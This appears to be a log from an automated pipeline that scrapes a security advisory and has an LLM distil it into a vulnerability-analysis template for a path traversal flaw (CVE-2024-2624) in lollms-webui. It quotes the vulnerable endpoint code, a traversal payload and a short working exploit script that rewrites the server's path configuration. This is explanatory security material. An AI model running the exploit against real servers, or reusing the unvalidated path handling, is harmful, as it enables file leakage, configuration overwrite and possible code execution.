@@ -1,0 +1,66 @@
+2026-08-09 23:46:28,850 - INFO     - Detected GitHub Security Advisory URL: https://github.com/advisories/GHSA-5p62-ppjr-4c45
+2026-08-09 23:46:28,851 - INFO     - Advisory ID: GHSA-5p62-ppjr-4c45
+2026-08-09 23:46:28,851 - INFO     - Fetching via web scraping...
+2026-08-09 23:46:30,227 - INFO     - Found CVE ID(s): CVE-2024-2624
+2026-08-09 23:46:30,228 - INFO     - Successfully extracted content from GitHub Security Advisory via web scraping
+2026-08-09 23:46:31,041 - INFO     - Fetching content from URL using undetected-chromedriver: https://github.com/parisneo/lollms-webui/commit/aeba79f3ea934331b8ecd625a58bae6e4f7e7d3f...
+2026-08-09 23:46:48,014 - INFO     - Fetching content from URL using undetected-chromedriver: https://huntr.com/bounties/39e17897-0e92-4473-91c7-f728322191aa...
+2026-08-09 23:47:05,634 - INFO     - Found CVE ID(s): CVE-2024-2624
+2026-08-09 23:47:06,668 - INFO     - Requesting LLM to distill thought-template...
+2026-08-09 23:47:10,403 - INFO     - Distilled thought-template:
+### Vulnerability Class: Path Traversal and Arbitrary File Overwrite/Leakage in inparisneo/lollms-webui (CVE-2024-2624, CWE-22)
+
+**Core Principle / Root Cause**: The application fails to sanitize and validate user-supplied path inputs (specifically `data.path` in the `/switch_personal_path` endpoint) before assigning them to critical configuration files. Furthermore, the application fails to clear or manage cached data properly when switching personal paths, allowing directory structures to overlap, persist, and expose sensitive files or enable arbitrary file overwrites.
+
+**Attack Pattern / Methodology**:
+- **HTTP Endpoint**: The vulnerable functionality is exposed via a GET endpoint at `/switch_personal_path` which expects a JSON body containing path parameters (`PersonalPathParameters`).
+- **Path Manipulation**: Because the application does not validate or restrict the input `path`, an attacker can supply relative or absolute paths (e.g., directory traversal sequences like `../`) to alter `lollms_personal_path` within `global_paths_cfg.yaml`.
+- **Sensitive Data Leakage via Caching**: When switching personal paths, the server retains previous cache data. By manipulating the path sequence (e.g., setting the personal path to a specific directory like `uploads` and subsequently binding it to a parent directory), data from restricted areas can be exposed or mirrored into accessible public directories.
+- **Arbitrary File Overwrites**: The failure to empty or clear directories when rebinding paths allows same-named directories to be mapped across different configurations with varying security levels, enabling attackers to overwrite critical application configurations (e.g., inside `configs`) which can potentially lead to Remote Code Execution (RCE).
+
+**Detection / Verification Strategy**:
+- Identify instances running `lollms-webui` where the `/switch_personal_path` endpoint is accessible.
+- Send a carefully crafted HTTP GET request with a JSON payload containing path traversal strings (e.g., `{"path": "../../../sensitive/path"}`).
+- Monitor whether the server accepts the path modification in `global_paths_cfg.yaml` and verify if subsequent requests expose files from outside the intended application scope.
+
+**Concrete Example Analysis**:
+The vulnerability can be triggered via the following vulnerable code snippet from `./lollms-webui/lollms_core/lollms/server/endpoints/lollms_user.py`:
+
+```python
+class PersonalPathParameters(BaseModel):
+    path:str
+
+@router.get("/switch_personal_path")
+def switch_personal_path(data:PersonalPathParameters):
+    path = data.path
+    global_paths_cfg = Path("./global_paths_cfg.yaml")
+    if global_paths_cfg.exists():
+        try:
+            cfg = BaseConfig()
+            cfg.load_config(global_paths_cfg)
+            cfg.lollms_personal_path = path
+            cfg.save_config(global_paths_cfg)
+            return {"status": True}      
+        except Exception as ex:
+            print(ex)
+            return {"status": False, 'error':f"Couldn't switch path: {ex}"}
+```
+
+To exploit this path traversal behavior, the following exploit script can be utilized:
+
+```python
+def exploit(
+    base_url: str,
+    path: str,
+):
+    
+    import requests
+    req = requests.get(f'{base_url}/switch_personal_path',
+                 json={'path': path},
+                 )
+    
+    if req.status_code == 200:
+        print(req.text)
+```
+
+**Why the example works**: The endpoint accepts a JSON payload containing the `path` parameter directly due to the `PersonalPathParameters(BaseModel)` definition. Because `cfg.lollms_personal_path = path` directly assigns this input without validation or normalization checks, it successfully writes arbitrary paths to the `global_paths_cfg.yaml` configuration file, redirecting the application's personal directory context to attacker-controlled locations on the filesystem.
